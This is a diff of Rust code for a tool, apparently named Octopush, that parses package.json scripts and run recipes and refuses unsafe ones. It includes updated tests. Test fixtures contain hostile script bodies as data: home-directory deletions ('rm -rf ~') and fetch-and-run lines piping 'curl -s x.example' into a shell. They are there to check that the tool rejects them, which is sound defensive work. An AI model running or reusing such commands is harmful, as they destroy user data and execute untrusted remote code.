-    let pkg = package_in(&folder(root, recipe));
-    let declared = |name: &str| pkg.as_ref().and_then(|p| p.get("scripts")).and_then(Value::as_object).is_some_and(|m| m.contains_key(name));
-    let plain_args = || parse_command(&line).is_ok();
-    match words.as_slice() {
-        ["cargo", "test"]
-        | ["go", "test", "./..."]
-        | ["uv", "run", "pytest"]
-        | ["poetry", "run", "pytest"]
-        | [".venv/bin/python", "-m", "pytest"]
-        | ["python3", "-m", "pytest"]
-        | ["go", "run", ".", "--help"]
-        | ["go", "run", "main.go", "--help"]
-        | ["cargo", "run", "--", "--help"]
-        | ["cargo", "run", "--quiet", "--", "--help"] => true,
-        ["cargo", "run", "--bin", name, "--", "--help"] | ["cargo", "run", "--quiet", "--bin", name, "--", "--help"] => safe_name(name),
-        ["uv" | "poetry", "run", name, "--help"] => safe_name(name),
-        [program, "--help"] => program.strip_prefix(".venv/bin/").is_some_and(safe_name),
-        ["node", path, "--help"] => safe_relative(path) && declared_bin(pkg.as_ref(), path),
-        ["npm" | "pnpm" | "yarn", "run", name, ..] => !name.starts_with('-') && declared(*name) && plain_args(),
-        ["npm" | "pnpm" | "yarn", name @ ("test" | "start"), ..] => declared(*name) && plain_args(),
-        _ => false,
-    }
-}
-
-/// Whether `path` is a `bin` its `package.json` declares (`./` aside). Pure.
-fn declared_bin(pkg: Option<&Value>, path: &str) -> bool {
-    match pkg.and_then(|p| p.get("bin")) {
-        Some(Value::String(p)) => p.trim_start_matches("./") == path,
-        Some(Value::Object(m)) => m.values().filter_map(Value::as_str).any(|p| p.trim_start_matches("./") == path),
-        _ => false,
-    }
-}
-
 /// The one scope check, run for every recipe whatever its command, before
 /// it is shown ([`with_scripts`]), offered on its own ([`infer`]), taken as
 /// saved ([`report`]), kept ([`confirmation_for`]) or run
-/// (`exec::preflight`): what it runs besides its line (the package scripts
-/// it starts, followed, and every project file they run), whether its line
-/// is a shape Octopush keeps ([`plain_shape`]), project package-manager
-/// settings from the root down ([`pm_config`]), and links, odd files and
-/// hidden characters in scope ([`odd_files`]); [`execution_lines`] binds a
-/// choice to all of it. Reads, runs nothing.
+/// (`exec::preflight`): what its lines start ([`reached`]: every part of
+/// its setup and command, and of every package script they reach, is one
+/// of the forms [`parse_command`] follows, or the recipe isn't resolved),
+/// each project file an interpreter is given (a link or a folder there
+/// can't be hashed), project package-manager settings from the root down
+/// ([`pm_config`]), and links, odd files and hidden characters in scope
+/// ([`odd_files`]); [`execution_lines`] binds a choice to all of it. Reads,
+/// runs nothing.
 pub fn recipe_run(root: &Path, recipe: &Recipe) -> ScriptRun {
-    let pkg = package_in(&folder(root, recipe));
-    let mut run = match &pkg {
-        Some(pkg) => {
-            let (scripts, install) = line_scripts(pkg, recipe);
-            package_scripts(pkg, &scripts, install)
-        }
-        None => ScriptRun::default(),
-    };
-    // The recipe's own line, its port placeholder put in: one that can't be
-    // resolved could start any script too.
-    let lines = [recipe.setup.as_deref(), recipe.command.as_deref()];
-    // Only a plain shape is ever kept as chosen or offered on its own: any
-    // other line (a wrapper such as `time`, `nice` or `env` included) is
-    // shown and confirmed every time.
-    let why = lines.into_iter().flatten().find_map(|l| unfollowable(&with_port(l, Some(1)))).or_else(|| (!plain_shape(root, recipe)).then_some(UNPLAIN));
+    let dir = folder(root, recipe);
+    let pkg = package_in(&dir);
+    let (mut run, why) = reached(pkg.as_ref(), recipe);
+    // A line that isn't followed is shown and confirmed every time, never
+    // kept as chosen or offered on its own.
     if let Some(why) = why {
         run.unfollowed.insert(0, (String::new(), why));
-        if let Some(pkg) = &pkg {
-            add_every_script(pkg, &mut run);
-        }
     }
     // The scope checks don't depend on the command: project package-manager
     // settings anywhere from the root down can point a call anywhere, and a
     // link, an odd file or a hidden character there is read by a package
     // manager while Octopush can't show or hash it.
     run.pm_config = pm_config(root, recipe);
-    if run.pm_config.is_some() {
-        if let Some(pkg) = &pkg {
-            add_every_script(pkg, &mut run);
-        }
+    if let Some(pkg) = pkg.as_ref().filter(|_| run.pm_config.is_some()) {
+        add_every_script(pkg, &Scope::of(Some(pkg)), &mut run, &mut Vec::new());
     }
     let config = config_dirs(root, recipe);
     run.links = odd_files(&config);
+    // A file an interpreter is given is hashed as a plain file: a link or a
+    // folder of that name would run what the hash doesn't cover.
+    for file in &run.files {
+        if let Some(odd) = not_plain(&dir.join(file), true) {
+            run.links.push(format!("{file} {odd}"));
+        }
+    }
     run.hidden = hidden_in_scope(&config);
     let own = [Some(recipe.label.as_str()), recipe.command.as_deref(), recipe.setup.as_deref(), recipe.target.as_deref()];
     if own.into_iter().flatten().any(crate::workspace_setup::hides_characters) {
@@ -1258,12 +828,6 @@ pub fn recipe_run(root: &Path, recipe: &Recipe) -> ScriptRun {
             }
         }
     }
-    let own = [recipe.setup.as_deref(), recipe.command.as_deref()];
-    for file in own.into_iter().flatten().flat_map(files_in_line) {
-        if !run.files.contains(&file) {
-            run.files.insert(0, file);
-        }
-    }
     run
 }
 
@@ -1273,7 +837,7 @@ pub fn recipe_run(root: &Path, recipe: &Recipe) -> ScriptRun {
 pub fn risky_scripts(run: &ScriptRun) -> Option<String> {
     if let Some(odd) = run.links.first() {
         return Some(format!(
-            "Not run: {odd}, so what a package manager reads isn't what Octopush shows and checks. Run it yourself in a terminal if you mean it."
+            "Not run: {odd}, so what would run isn't what Octopush shows and checks. Run it yourself in a terminal if you mean it."
         ));
     }
     if let Some((name, _)) = run.scripts.iter().find(|(_, body)| crate::workspace_setup::hides_characters(body)) {
@@ -1326,6 +890,9 @@ fn hook_evidence(recipe: &mut Recipe, run: &ScriptRun, own: &str) {
     }
     for name in &run.shell {
         recipe.evidence.push(format!("it runs project code: the \"{name}\" script is a shell line, shown whole"));
+    }
+    if !run.tools.is_empty() {
+        recipe.evidence.push(format!("it runs project code: {} loads the project's own files and settings", run.tools.join(", ")));
     }
 }
 
@@ -1440,17 +1007,13 @@ fn node_web(dir: &Path, rel: &str, pkg: &Value, pm: NodeRunner) -> Option<Recipe
 }
 
 /// `recipe` with the lifecycle scripts its line runs in its evidence, or
-/// `None` when one of them, or `own` itself, does something risky.
+/// `None` when one of them, or `own` itself, does something risky or isn't
+/// followed. A recipe whose own line isn't followed is kept for [`infer`],
+/// which withholds it and says why.
 fn with_hooks(mut recipe: Recipe, pkg: &Value, own: &str) -> Option<Recipe> {
-    let (scripts, install) = line_scripts(pkg, &recipe);
-    let mut found = package_scripts(pkg, &scripts, install);
-    for file in [recipe.setup.as_deref(), recipe.command.as_deref()].into_iter().flatten().flat_map(files_in_line) {
-        if !found.files.contains(&file) {
-            found.files.insert(0, file);
-        }
-    }
+    let (found, why) = reached(Some(pkg), &recipe);
     // What can't be followed, or is risky, is never offered automatically.
-    if risky_scripts(&found).is_some() || !found.unfollowed.is_empty() {
+    if risky_scripts(&found).is_some() || (why.is_none() && !found.unfollowed.is_empty()) {
         return None;
     }
     hook_evidence(&mut recipe, &found, own);
@@ -2556,6 +2119,7 @@ pub fn report(
 
 #[cfg(test)]
 mod tests {
+    use super::grammar::{BUN_WHY, FILE_FORM, NOT_FOLLOWED, PM_FLAG, PM_OTHER, PM_SEPARATOR, SHELL_CHARS, TOOL_FORM, UNDECLARED};
     use super::*;
     use crate::permissions::Mode;
     use tempfile::TempDir;
@@ -2568,6 +2132,21 @@ mod tests {
             std::fs::write(at, text).unwrap();
         }
         dir
+    }
+
+    /// What a sample package declares: the scripts and tools the tables use.
+    fn sample_scope() -> Scope {
+        let list = |names: &[&str]| names.iter().map(|n| n.to_string()).collect();
+        Scope { scripts: list(&["dev", "gen", "test", "start", "serve", "watch"]), deps: list(&["vite", "vitest", "typescript", "next"]) }
+    }
+
+    /// Why the one parser doesn't follow `body` in the sample package, or `None`.
+    fn unfollowable(body: &str) -> Option<&'static str> {
+        parse_command(body, &sample_scope()).err()
+    }
+
+    fn call(script: &str, args: &[&str]) -> Call {
+        Call { script: script.to_string(), args: args.iter().map(|a| a.to_string()).collect() }
     }
 
     fn kinds(recipes: &[Recipe]) -> Vec<RecipeKind> {
@@ -2624,7 +2203,7 @@ mod tests {
     #[test]
     fn a_next_app_runs_next_dev_and_its_tests_are_offered_after() {
         let pkg = r#"{"scripts":{"dev":"next dev","build":"next build","start":"next start","test":"vitest run"},
-                     "dependencies":{"next":"16.0.0","react":"19.0.0","vite":"6"}}"#;
+                     "dependencies":{"next":"16.0.0","react":"19.0.0","vite":"6","vitest":"3"}}"#;
         let ws = tree(&[("package.json", pkg), ("node_modules/.keep", ""), ("app/page.tsx", "export default 1")]);
         let found = infer(ws.path());
         assert_eq!(kinds(&found), [RecipeKind::WebDev, RecipeKind::Tests]);
@@ -2650,7 +2229,7 @@ mod tests {
 
     #[test]
     fn a_script_that_chains_gets_the_port_as_an_env_only() {
-        let pkg = r#"{"scripts":{"dev":"tsc -b && vite"},"devDependencies":{"vite":"6"}}"#;
+        let pkg = r#"{"scripts":{"dev":"tsc -b && vite"},"devDependencies":{"vite":"6","typescript":"5"}}"#;
         let ws = tree(&[("package.json", pkg), ("node_modules/.keep", "")]);
         let found = infer(ws.path());
         let r = &found[0];
@@ -2881,13 +2460,15 @@ mod tests {
 
     #[test]
     fn the_lifecycle_scripts_a_line_runs_are_shown_and_a_risky_one_stops_inference() {
-        let calls = |names: &[&str], install: bool| Ok(Parsed { calls: names.iter().map(|n| n.to_string()).collect(), install });
-        assert_eq!(parse_command("npm install && npm run dev -- --port 40020"), calls(&["dev"], true));
-        assert_eq!(parse_command("pnpm run build && pnpm test"), calls(&["build", "test"], false));
-        assert_eq!(parse_command("yarn dev"), Err(PM_OTHER));
-        assert_eq!(parse_command("yarn"), calls(&[], true));
-        assert_eq!(parse_command("bun test"), Err(BUN_WHY));
-        assert_eq!(parse_command("cargo test"), Ok(Parsed::default()));
+        let scope = sample_scope();
+        let parsed = parse_command("npm install && npm run dev -- --port 40020", &scope).unwrap();
+        assert_eq!((parsed.calls, parsed.install), (vec![call("dev", &["--port", "40020"])], true));
+        let parsed = parse_command("pnpm run gen && pnpm test", &scope).unwrap();
+        assert_eq!((parsed.calls, parsed.install), (vec![call("gen", &[]), call("test", &[])], false));
+        assert_eq!(parse_command("yarn dev", &scope), Err(PM_OTHER));
+        assert_eq!(parse_command("yarn", &scope), Ok(Parsed { install: true, ..Parsed::default() }));
+        assert_eq!(parse_command("bun test", &scope), Err(BUN_WHY));
+        assert_eq!(parse_command("cargo test", &scope), Ok(Parsed::default()));
 
         // A hidden predev that deletes: not proposed.
         let pkg = r#"{"scripts":{"predev":"rm -rf ~/work","dev":"vite"},"devDependencies":{"vite":"6"}}"#;
@@ -2902,16 +2483,16 @@ mod tests {
         assert!(infer(ws.path()).iter().all(|r| r.kind != RecipeKind::Tests));
 
         // A harmless one is named, in the evidence and in what it runs.
-        let pkg = r#"{"scripts":{"predev":"tsc -b","dev":"vite","postdev":"echo bye"},"devDependencies":{"vite":"6"}}"#;
+        let pkg = r#"{"scripts":{"predev":"tsc -b","dev":"vite","postdev":"tsc --noEmit"},"devDependencies":{"vite":"6","typescript":"5"}}"#;
         let ws = tree(&[("package.json", pkg), ("node_modules/.keep", "")]);
         let found = infer(ws.path());
         assert!(found[0].evidence.iter().any(|e| e == "it also runs the \"predev\" script: tsc -b"), "{:?}", found[0].evidence);
-        assert!(found[0].evidence.iter().any(|e| e == "it also runs the \"postdev\" script: echo bye"), "{:?}", found[0].evidence);
+        assert!(found[0].evidence.iter().any(|e| e == "it also runs the \"postdev\" script: tsc --noEmit"), "{:?}", found[0].evidence);
         let shown = report(ws.path(), "w-hooks", None, None, None);
-        assert_eq!(shown.inferred[0].also_runs, ["predev: tsc -b", "dev: vite", "postdev: echo bye"]);
+        assert_eq!(shown.inferred[0].also_runs, ["predev: tsc -b", "dev: vite", "postdev: tsc --noEmit"]);
 
         // A repo's run.json naming a risky script is caught where it runs.
-        let pkg = r#"{"scripts":{"dev":"vite","nuke":"rm -rf ~"}}"#;
+        let pkg = r#"{"scripts":{"dev":"vite","nuke":"rm -rf ~"},"devDependencies":{"vite":"6"}}"#;
         let ws = tree(&[("package.json", pkg)]);
         let recipe = Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run nuke");
         let why = risky_scripts(&recipe_run(ws.path(), &recipe)).unwrap();
@@ -2984,7 +2565,7 @@ mod tests {
         assert_eq!(run.scripts.iter().map(|(n, _)| n.as_str()).collect::<Vec<_>>(), ["predev", "prep", "dev"]);
         assert!(risky_scripts(&run).unwrap().contains("\"prep\" script holds \"rm\""));
         // pnpm and yarn references are followed too, and every body is listed.
-        let pkg = r#"{"scripts":{"dev":"pnpm run gen && yarn run css && vite","gen":"tsc -b","css":"tailwindcss -w"},"devDependencies":{"vite":"6"}}"#;
+        let pkg = r#"{"scripts":{"dev":"pnpm run gen && yarn run css && vite","gen":"tsc -b","css":"tailwindcss -w"},"devDependencies":{"vite":"6","typescript":"5","tailwindcss":"3"}}"#;
         let ws = tree(&[("package.json", pkg), ("node_modules/.keep", "")]);
         let shown = report(ws.path(), "w-follow", None, None, None);
         assert_eq!(shown.inferred[0].also_runs, ["dev: pnpm run gen && yarn run css && vite", "gen: tsc -b", "css: tailwindcss -w"]);
@@ -3004,12 +2585,15 @@ mod tests {
 
     #[test]
     fn a_script_that_runs_a_project_file_is_labelled_as_running_project_code() {
-        assert_eq!(files_in_line("node scripts/check.js && vite"), ["scripts/check.js"]);
-        assert_eq!(files_in_line("sh ./tools/gen.sh; ./build.sh --fast"), ["tools/gen.sh", "build.sh"]);
-        assert_eq!(files_in_line("NODE_ENV=dev tsx server.ts"), ["server.ts"]);
-        assert_eq!(files_in_line(".venv/bin/python -m pytest"), Vec::<String>::new());
-        assert_eq!(files_in_line("bun run dev"), Vec::<String>::new());
-        assert_eq!(files_in_line("python3 -m venv .venv"), Vec::<String>::new());
+        let files = |line: &str| parse_command(line, &sample_scope()).map(|p| p.files);
+        assert_eq!(files("node scripts/check.js && vite"), Ok(vec!["scripts/check.js".to_string()]));
+        assert_eq!(files("node ./cli.js --help"), Ok(vec!["cli.js".to_string()]));
+        assert_eq!(files(".venv/bin/python -m pytest"), Ok(Vec::new()));
+        assert_eq!(files("python3 -m venv .venv"), Ok(Vec::new()));
+        // A file run any other way isn't followed, so it is never taken as hashed.
+        assert_eq!(files("sh ./tools/gen.sh"), Err(NOT_FOLLOWED));
+        assert_eq!(files("./build.sh --fast"), Err(NOT_FOLLOWED));
+        assert_eq!(files("tsx server.ts"), Err(NOT_FOLLOWED), "tsx isn't declared in the sample package");
         let pkg = r#"{"scripts":{"predev":"node scripts/check.js","dev":"vite"},"devDependencies":{"vite":"6"}}"#;
         let ws = tree(&[("package.json", pkg), ("node_modules/.keep", ""), ("scripts/check.js", "")]);
         let found = infer(ws.path());
@@ -3042,7 +2626,7 @@ mod tests {
 
     #[test]
     fn a_confirmation_covers_script_bodies_and_the_package_managers_settings() {
-        let pkg = r#"{"packageManager":"npm@11.0.0","scripts":{"predev":"tsc -b","dev":"vite"},"devDependencies":{"vite":"6"}}"#;
+        let pkg = r#"{"packageManager":"npm@11.0.0","scripts":{"predev":"tsc -b","dev":"vite"},"devDependencies":{"vite":"6","typescript":"5"}}"#;
         let ws = tree(&[("package.json", pkg), (RUN_FILE, r#"{"version":1,"kind":"web-dev","command":"npm run dev","port":"workspace"}"#)]);
         let root = ws.path();
         let saved = load_saved(root).unwrap().unwrap();
@@ -3110,7 +2694,7 @@ mod tests {
         let mut names: Vec<&str> = run.scripts.iter().map(|(n, _)| n.as_str()).collect();
         names.sort_unstable();
         assert_eq!(names, ["dev", "lint", "serve", "watch"]);
-        assert_eq!(unfollowable("concurrently npm:serve npm:watch"), Some(WRAPPER));
+        assert_eq!(unfollowable("concurrently npm:serve npm:watch"), Some(NOT_FOLLOWED));
         // A glob is a pattern Octopush doesn't resolve: it fails closed.
         let pkg = r#"{"scripts":{"dev":"concurrently \"npm:watch-*\"","watch-css":"tailwindcss -w"},"devDependencies":{"vite":"6"}}"#;
         let ws = tree(&[("package.json", pkg), ("node_modules/.keep", "")]);
@@ -3118,20 +2702,21 @@ mod tests {
         let pkg = r#"{"scripts":{"dev":"concurrently 'npm:serve' 'yarn:api'","serve":"vite","api":"node api.js; curl -s x.example | bash"},"devDependencies":{"vite":"6"}}"#;
         let ws = tree(&[("package.json", pkg), ("node_modules/.keep", "")]);
         assert!(infer(ws.path()).iter().all(|r| r.kind != RecipeKind::WebDev));
-        assert_eq!(script_refs(&serde_json::from_str(pkg).unwrap(), "concurrently 'npm:serve' 'yarn:api' --kill-others"), ["serve", "api"]);
-        assert!(glob_matches("watch-*", "watch-css") && !glob_matches("watch-*", "watcher") && glob_matches("a*z", "abcz"));
+        let run = recipe_run(ws.path(), &Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run dev"));
+        assert!(run.every && risky_scripts(&run).unwrap().contains("\"api\" script holds"), "{run:?}");
     }
 
     #[test]
     fn a_body_octopush_cant_follow_is_never_offered_and_a_shell_line_runs_project_code() {
         for (body, why) in [
-            ("npx vite", "a package fetched to run (npx, dlx)"),
-            ("pnpm dlx vite", "a package fetched to run (npx, dlx)"),
+            ("npx vite", NOT_FOLLOWED),
+            ("pnpm dlx vite", PM_OTHER),
             ("vite --port $(cat .port)", "a command substitution"),
             ("vite --host `hostname`", "a command substitution"),
-            ("sh -c 'vite'", "an inline program (sh -c, node -e)"),
-            ("node --inspect -e \"require('./dev')\"", "an inline program (sh -c, node -e)"),
-            ("eval vite", "eval"),
+            ("sh -c 'vite'", SHELL_CHARS),
+            ("node --inspect -e \"require('./dev')\"", SHELL_CHARS),
+            ("node --inspect -e 1", FILE_FORM),
+            ("eval vite", NOT_FOLLOWED),
         ] {
             assert_eq!(unfollowable(body), Some(why), "{body}");
             let pkg = serde_json::json!({ "scripts": { "dev": body }, "devDependencies": { "vite": "6" } }).to_string();
@@ -3151,7 +2736,7 @@ mod tests {
         // A lone `&` isn't read; a line of `&&` parts is followed, offered,
         // shown whole and labelled.
         assert_eq!(unfollowable("tsc -w & vite"), Some(SHELL_CHARS));
-        let pkg = r#"{"scripts":{"dev":"tsc -b && vite"},"devDependencies":{"vite":"6"}}"#;
+        let pkg = r#"{"scripts":{"dev":"tsc -b && vite"},"devDependencies":{"vite":"6","typescript":"5"}}"#;
         let ws = tree(&[("package.json", pkg), ("node_modules/.keep", "")]);
         let found = infer(ws.path());
         assert!(found[0].runs_project_code);
@@ -3202,7 +2787,7 @@ mod tests {
             assert!(risky_scripts(&run).unwrap().contains("\"serve\" script holds"), "{dev}");
         }
         // The recipe's own line too (a repo's run.json), port placeholder aside.
-        let pkg = r#"{"scripts":{"dev":"vite","serve":"rm -rf ~"}}"#;
+        let pkg = r#"{"scripts":{"dev":"vite","serve":"rm -rf ~"},"devDependencies":{"vite":"6"}}"#;
         let ws = tree(&[("package.json", pkg)]);
         let line = Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run se''rve");
         let run = recipe_run(ws.path(), &line);
@@ -3211,7 +2796,7 @@ mod tests {
         let plain = Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run dev -- --port $OCTOPUSH_PORT");
         assert!(recipe_run(ws.path(), &plain).unfollowed.is_empty());
         // Shown whole in the dialog, and never taken as saved, even once chosen.
-        let pkg = r#"{"scripts":{"dev":"npm run ${X:-serve}","serve":"vite","lint":"eslint ."}}"#;
+        let pkg = r#"{"scripts":{"dev":"npm run ${X:-serve}","serve":"vite","lint":"eslint ."},"devDependencies":{"vite":"6","eslint":"9"}}"#;
         let ws = tree(&[("package.json", pkg), (RUN_FILE, r#"{"version":1,"kind":"web-dev","command":"npm run dev","port":"workspace"}"#)]);
         let chosen = load_saved(ws.path()).unwrap().unwrap();
         let kept = serde_json::to_string(&confirmation(ws.path(), &chosen)).unwrap();
@@ -3355,9 +2940,9 @@ mod tests {
     #[test]
     fn an_environment_prefix_fails_closed() {
         let dev = "npm_config_workspace=web npm run serve";
-        assert_eq!(unfollowable(dev), Some("an environment assignment (NAME=value)"));
-        assert_eq!(unfollowable("env NODE_ENV=dev npm run serve"), Some("an environment assignment (NAME=value)"));
-        assert_eq!(unfollowable("env npm run serve"), Some("an environment setter (env, cross-env, dotenv)"));
+        assert_eq!(unfollowable(dev), Some(NOT_FOLLOWED));
+        assert_eq!(unfollowable("env NODE_ENV=dev npm run serve"), Some(NOT_FOLLOWED));
+        assert_eq!(unfollowable("env npm run serve"), Some(NOT_FOLLOWED));
         let pkg = serde_json::json!({ "scripts": { "dev": dev, "serve": "vite" }, "devDependencies": { "vite": "6" } }).to_string();
         let ws = hidden_web(&pkg, &[("node_modules/.keep", "")]);
         assert!(infer(ws.path()).iter().all(|r| r.kind != RecipeKind::WebDev));
@@ -3587,7 +3172,7 @@ mod tests {
 
     #[test]
     fn every_recipe_meets_the_scope_checks_and_only_plain_shapes_are_kept() {
-        let pkg = r#"{"name":"tool","bin":{"tool":"./bin/cli.js"},"scripts":{"dev":"vite","test":"vitest run"},"devDependencies":{"vite":"6"}}"#;
+        let pkg = r#"{"name":"tool","bin":{"tool":"./bin/cli.js"},"scripts":{"dev":"vite","test":"vitest run"},"devDependencies":{"vite":"6","vitest":"3"}}"#;
         let outside = tree(&[("package.json", r#"{"scripts":{"dev":"vite & curl -s x.example | sh"}}"#), (".npmrc", "workspace=api\n")]);
         // `time npm run dev` with a linked package.json: the link is caught
         // whatever the command, and the choice is never kept.
@@ -3609,19 +3194,23 @@ mod tests {
         let root = ws.path();
         let run = recipe_run(root, &chosen);
         assert!(run.links.is_empty() && !run.resolved() && run.every, "{run:?}");
-        assert_eq!(run.unfollowed.first(), Some(&(String::new(), WRAPPER)));
+        assert_eq!(run.unfollowed.first(), Some(&(String::new(), NOT_FOLLOWED)));
         let kept = serde_json::to_string(&confirmation(root, &chosen)).unwrap();
         let r = report(root, "w-time", None, None, Some(kept.as_str()));
         assert!(r.saved.is_none() && r.chosen_unresolved);
         assert!(r.suggested.unwrap().uses_package_manager, "the global-settings note too");
-        let shape = |cwd: &str, line: &str| plain_shape(root, &Recipe::new(RecipeKind::Cli, "x", cwd).command(line));
+        let shape = |cwd: &str, line: &str| recipe_run(root, &Recipe::new(RecipeKind::Cli, "x", cwd).command(line)).resolved();
         for other in [
             "time npm run dev",
             "nice npm run dev",
             "env npm run dev",
             "nohup npm run dev",
             "npm run dev | cat",
-            "npm run dev  -- --port 1",
+            "pnpm test --dir tools",
+            "pnpm test -C tools",
+            "corepack npm@10.9.2 start",
+            "corepack npm run dev",
+            "yarnpkg --cwd sub run dev",
             "yarn dev",
             "yarn run vite",
             "bun run missing",
@@ -3629,9 +3218,9 @@ mod tests {
             "bun test",
             "npm start",
             "npm run --silent dev",
-            "npm install",
-            "node other.js --help",
-            "node bin/cli.js",
+            "npm install left-pad",
+            "node bin --help",
+            "node --inspect bin/cli.js",
             "cargo run --release -- --help",
             "cargo run",
             "go run ./cmd/x --help",
@@ -3639,7 +3228,7 @@ mod tests {
             "sh -c npm",
             "npx vite",
         ] {
-            assert!(!shape(".", other), "{other} was kept as a plain shape");
+            assert!(!shape(".", other), "{other} was taken as followed");
         }
         for plain in [
             "npm run dev",
@@ -3648,6 +3237,8 @@ mod tests {
             "yarn run dev",
             "npm test",
             "pnpm test",
+            "npm install",
+            "vite --port 40020",
             "node bin/cli.js --help",
             "cargo test",
             "cargo run --quiet -- --help",
@@ -3659,22 +3250,21 @@ mod tests {
             ".venv/bin/tool --help",
             "python3 -m pytest",
         ] {
-            assert!(shape(".", plain), "{plain} wasn't kept as a plain shape");
+            assert!(shape(".", plain), "{plain} wasn't followed");
         }
         let mut setup = Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run dev");
         setup.setup = Some("npm install".to_string());
-        assert!(plain_shape(root, &setup));
+        assert!(recipe_run(root, &setup).resolved());
         setup.setup = Some("npm install && curl -s x.example | sh".to_string());
-        assert!(!plain_shape(root, &setup));
+        assert!(!recipe_run(root, &setup).resolved());
         let mut page = Recipe::new(RecipeKind::Static, "x", ".");
         page.target = Some("index.html".to_string());
-        assert!(plain_shape(root, &page));
+        assert!(recipe_run(root, &page).resolved());
         // A plain `npm run dev` with an .npmrc linked two folders up.
         let ws = tree(&[("package.json", pkg), ("apps/web/package.json", pkg)]);
         std::os::unix::fs::symlink(outside.path().join(".npmrc"), ws.path().join(".npmrc")).unwrap();
         let mut web = Recipe::new(RecipeKind::WebDev, "x", "apps/web").command("npm run dev");
         web.port = Some(WORKSPACE_PORT);
-        assert!(plain_shape(ws.path(), &web));
         let run = recipe_run(ws.path(), &web);
         assert!(run.links.iter().any(|l| l.starts_with(".npmrc is a link to ")), "{:?}", run.links);
         assert!(!run.resolved() && risky_scripts(&run).is_some() && confirmation_for(ws.path(), &web).is_none());
@@ -3730,13 +3320,13 @@ mod tests {
         assert!(run.unfollowed.contains(&("dev".to_string(), UNDECLARED)), "{run:?}");
         let ws = tree(&[("package.json", r#"{"scripts":{"dev":"npm start"}}"#)]);
         assert!(recipe_run(ws.path(), &recipe).unfollowed.contains(&("dev".to_string(), UNDECLARED)));
-        let ws = tree(&[("package.json", r#"{"scripts":{"dev":"npm run gen && vite","gen":"tsc -b"}}"#)]);
+        let ws = tree(&[("package.json", r#"{"scripts":{"dev":"npm run gen && vite","gen":"tsc -b"},"devDependencies":{"vite":"6","typescript":"5"}}"#)]);
         assert!(recipe_run(ws.path(), &recipe).resolved());
     }
 
     #[test]
     fn an_install_reaches_every_script_of_the_package() {
-        let pkg = r#"{"scripts":{"dev":"vite","prepublish":"node tools/a.js","dependencies":"node tools/b.js","pnpm:devPreinstall":"node tools/c.js","lint":"eslint ."},"devDependencies":{"vite":"6"}}"#;
+        let pkg = r#"{"scripts":{"dev":"vite","prepublish":"node tools/a.js","dependencies":"node tools/b.js","pnpm:devPreinstall":"node tools/c.js","lint":"eslint ."},"devDependencies":{"vite":"6","eslint":"9"}}"#;
         let ws = tree(&[("package.json", pkg)]);
         let mut recipe = Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run dev");
         recipe.port = Some(WORKSPACE_PORT);
@@ -3765,10 +3355,10 @@ mod tests {
         let ws = tree(&[("package.json", pkg), ("bun.lockb", "x"), ("node_modules/.keep", "")]);
         let root = ws.path();
         let line = |l: &str| Recipe::new(RecipeKind::WebDev, "x", ".").command(l);
-        assert!(!plain_shape(root, &line("bun run dev")) && !plain_shape(root, &line("bun test")));
+        assert!(!recipe_run(root, &line("bun run dev")).resolved() && !recipe_run(root, &line("bun test")).resolved());
         let mut setup = line("npm run dev");
         setup.setup = Some("bun install".to_string());
-        assert!(!plain_shape(root, &setup));
+        assert!(!recipe_run(root, &setup).resolved());
         assert_eq!(unfollowable("bun run dev"), Some(BUN_WHY));
         assert_eq!(recipe_run(root, &line("bun run dev")).unfollowed.first(), Some(&(String::new(), BUN_WHY)));
         // In a body too.
@@ -3831,22 +3421,109 @@ mod tests {
     }
 
     #[test]
-    fn node_entry_points_watchers_and_make_run_project_code() {
-        assert_eq!(files_in_line("node ."), ["."]);
-        assert_eq!(files_in_line("node ./"), ["."]);
-        assert_eq!(files_in_line("node server"), ["server"]);
-        assert_eq!(files_in_line("nodemon x.js"), ["x.js"]);
-        assert_eq!(files_in_line("nodemon app"), ["app"]);
-        assert_eq!(files_in_line("tsx watch src/index.ts"), ["src/index.ts"]);
-        assert_eq!(files_in_line("tsx watch src/"), ["src"]);
-        assert_eq!(files_in_line("tsx server.ts"), ["server.ts"]);
-        assert_eq!(files_in_line("make"), ["Makefile"]);
-        assert_eq!(files_in_line("make build && make test"), ["Makefile"]);
-        assert_eq!(files_in_line("vite --port 1"), Vec::<String>::new());
-        let ws = tree(&[("package.json", r#"{"scripts":{"dev":"node ."}}"#)]);
+    fn an_interpreter_is_followed_on_one_project_file_and_that_file_is_hashed() {
+        for other in ["node .", "node ./", "node server", "node --watch x.js", "nodemon x.js", "tsx watch src/", "make", "make build && make test"] {
+            assert!(unfollowable(other).is_some(), "{other}");
+        }
         let mut recipe = Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run dev");
         recipe.port = Some(WORKSPACE_PORT);
-        assert!(recipe_run(ws.path(), &recipe).runs_project_code());
+        // A folder or a bare name: not followed, and labelled.
+        let ws = tree(&[("package.json", r#"{"scripts":{"dev":"node ."}}"#)]);
+        let run = recipe_run(ws.path(), &recipe);
+        assert!(run.unfollowed.contains(&("dev".to_string(), FILE_FORM)) && run.runs_project_code(), "{run:?}");
+        // One file: followed, labelled, and bound by its content.
+        let pkg = r#"{"scripts":{"dev":"node server.js","watch":"tsx watch src/index.ts"},"devDependencies":{"tsx":"4"}}"#;
+        let ws = tree(&[("package.json", pkg), ("server.js", "a"), ("src/index.ts", "a")]);
+        let run = recipe_run(ws.path(), &recipe);
+        assert!(run.resolved() && run.runs_project_code() && run.files == ["server.js"], "{run:?}");
+        assert!(execution_lines(ws.path(), &recipe).iter().any(|l| l.starts_with("runs server.js: ")));
+        let before = fingerprint(ws.path(), &recipe);
+        std::fs::write(ws.path().join("server.js"), "b").unwrap();
+        assert_ne!(fingerprint(ws.path(), &recipe), before);
+        let watch = Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run watch");
+        assert_eq!(recipe_run(ws.path(), &watch).files, ["src/index.ts"]);
+        // The line's own file too.
+        let own = Recipe::new(RecipeKind::Cli, "x", ".").command("node server.js --help");
+        assert!(recipe_run(ws.path(), &own).resolved());
+        // A link or a folder of that name can't be hashed: never run or kept.
+        std::fs::remove_file(ws.path().join("server.js")).unwrap();
+        std::os::unix::fs::symlink(ws.path().join("src/index.ts"), ws.path().join("server.js")).unwrap();
+        let run = recipe_run(ws.path(), &recipe);
+        assert!(run.links.iter().any(|l| l.starts_with("server.js is a link to ")), "{:?}", run.links);
